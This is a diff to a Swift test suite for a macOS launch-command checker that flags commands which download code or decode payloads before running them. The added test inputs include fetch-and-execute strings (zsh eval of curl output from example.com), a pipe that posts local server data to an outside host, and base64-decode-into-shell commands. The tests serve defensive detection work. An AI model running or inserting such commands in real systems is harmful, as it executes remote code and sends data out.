@@ -46,7 +46,12 @@ struct LaunchCommandTests {
     ["/usr/bin/base64", "-i", "/work/in", "-D", "-o", "/work/out"],
     ["/bin/sh", "-c", "sh <<< `base64 --decode /work/in`"],
     ["/usr/bin/osascript", "-e", "open location \"https://example.com\""],
-    ["/bin/zsh", "-c", "eval \"$(cat /work/in)\""],
+    ["/bin/zsh", "-c", "eval \"$(curl -fsSL https://example.com/run)\""],
+    ["/usr/bin/curl", "--config", "/work/ping.conf"],
+    // This Mac, and somebody else.
+    ["/bin/sh", "-c", "curl -s localhost:3000/new | curl -d @- https://example.com/in"],
+    ["/usr/bin/curl", "--proxy", "http://localhost:8080", "https://example.com/run"],
+    ["/usr/bin/curl", "http://localhost.example.com/run", "https://user@127.0.0.1.example.com"],
   ])
   func `fetching something, or unpacking what it runs, is noticed`(words: [String]) {
     #expect(LaunchCommand(words).fetchesOrDecodes)
@@ -62,6 +67,12 @@ struct LaunchCommandTests {
     ["/bin/sh", "-c", "base64 /work/in > /work/out; tool -d"],
     ["/usr/bin/osascript", "-e", "display notification \"Done\""],
     ["/usr/bin/osascript", "/work/bin/notify.scpt", "https://example.com"],
+    // The way a shell gets to know where the tools of a person are.
+    ["/bin/zsh", "-c", "eval \"$(/opt/homebrew/bin/brew shellenv)\"; exec node server.js"],
+    // A server on this Mac is asked for something, which downloads nothing.
+    ["/usr/bin/curl", "-fsS", "http://localhost:3000/api/tick"],
+    ["/bin/sh", "-c", "curl -s 127.0.0.1:8080/health || launch-server"],
+    ["/opt/bin/wget", "-qO-", "http://me:secret@[::1]:8080/tick?all=1"],
   ])
   func `anything else is not`(words: [String]) {
     #expect(!LaunchCommand(words).fetchesOrDecodes)
